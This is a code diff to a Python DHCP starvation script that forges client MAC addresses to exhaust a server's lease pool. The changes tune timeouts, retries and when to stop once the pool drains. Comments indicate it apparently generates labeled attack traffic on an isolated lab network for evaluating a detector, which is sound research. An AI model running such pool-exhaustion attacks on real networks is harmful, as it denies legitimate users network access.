@@ -129,14 +129,26 @@ def main():
                         help="forged clients to attempt (default %d = pool-benign+margin)" % DEFAULT_COUNT)
     parser.add_argument("--gap", type=float, default=0.0,
                         help="seconds between forged clients (default 0, as fast as the server allows)")
-    parser.add_argument("--timeout", type=float, default=3.0,
-                        help="seconds to wait for each server reply (default 3)")
-    parser.add_argument("--retries", type=int, default=2,
-                        help="retries per forged client to absorb missed replies (default 2)")
-    parser.add_argument("--stop-when-drained", action="store_true",
-                        help="stop early once DRAIN_STREAK clients in a row get no lease")
-    parser.add_argument("--drain-streak", type=int, default=8,
-                        help="with --stop-when-drained, consecutive failures meaning empty pool (default 8)")
+    parser.add_argument("--timeout", type=float, default=1.0,
+                        help="seconds to wait for each server reply while grabbing "
+                             "(default 1; on the isolated lab LAN the server offers in "
+                             "milliseconds, so this only bounds the dead wait on a miss)")
+    parser.add_argument("--drain-timeout", type=float, default=0.5,
+                        help="offer-wait seconds once the pool looks drained (default 0.5): "
+                             "after a client gets no lease, subsequent clients use this "
+                             "shorter wait with no retry, so the server's silence is not "
+                             "paid for at full timeout*retries each")
+    parser.add_argument("--retries", type=int, default=1,
+                        help="retries per forged client to absorb missed replies while "
+                             "grabbing (default 1); the drain phase uses no retry")
+    parser.add_argument("--drain-streak", type=int, default=3,
+                        help="consecutive no-lease clients taken to mean the pool is "
+                             "empty, at which point the attack stops (default 3)")
+    parser.add_argument("--no-stop-when-drained", dest="stop_when_drained",
+                        action="store_false",
+                        help="keep attempting the full --count even after the pool drains "
+                             "(default: stop once --drain-streak clients in a row fail)")
+    parser.set_defaults(stop_when_drained=True)
     args = parser.parse_args()
 
     if not 1 <= args.count <= 65534:
@@ -144,29 +156,44 @@ def main():
 
     conf.checkIPaddr = False
     log("starting DHCP starvation: %d forged clients (retries=%d)" % (args.count, args.retries))
-    # By default we attempt the full capped count: the server logs every
-    # DISCOVER regardless of whether we win the reply race, so the flood (and
-    # the resulting pool exhaustion) does not depend on capturing each OFFER.
+    # The server logs every DISCOVER whether or not we win the reply race, so the
+    # flood (and the pool exhaustion) does not depend on capturing each OFFER.
     captured = []
     refused = 0
     streak = 0
+    drained = False   # a prior client got no lease -> pool likely empty
     for i in range(1, args.count + 1):
         mac = forged_mac(i)
-        ip = grab(mac, args.timeout, args.retries)
+        # While grabbing, give each client the full timeout and a retry so leases
+        # are reliably held.  Once a client has failed, the pool is almost
+        # certainly empty and the server will not offer at all, so the rest wait
+        # only --drain-timeout with no retry: this keeps the attack a tight burst
+        # that stops within a few seconds of exhaustion, instead of spraying sparse
+        # DISCOVERs for timeout*retries per remaining client (those sparse
+        # post-drain packets would otherwise label many silent windows as attack
+        # and depress recall).  A success clears the flag, so a transient miss
+        # mid-drain does not stick.
+        if drained:
+            ip = grab(mac, args.drain_timeout, 0)
+        else:
+            ip = grab(mac, args.timeout, args.retries)
         if ip is not None:
             captured.append(ip)
             streak = 0
+            drained = False
             log("%s: grabbed %s  (%d held)" % (mac, ip, len(captured)))
         else:
             refused += 1
             streak += 1
+            drained = True
             log("%s: no lease (streak %d)" % (mac, streak))
             if args.stop_when_drained and streak >= args.drain_streak:
-                log("pool appears drained (%d consecutive failures)" % streak)
+                log("pool appears drained (%d consecutive failures); stopping" % streak)
                 break
         if args.gap:
             time.sleep(args.gap)
-    log("done: %d addresses held, %d failed, %d forged clients" % (len(captured), refused, len(captured) + refused))
+    log("done: %d addresses held, %d failed, %d forged clients attempted"
+        % (len(captured), refused, len(captured) + refused))
     return 0 if captured else 1
 
 
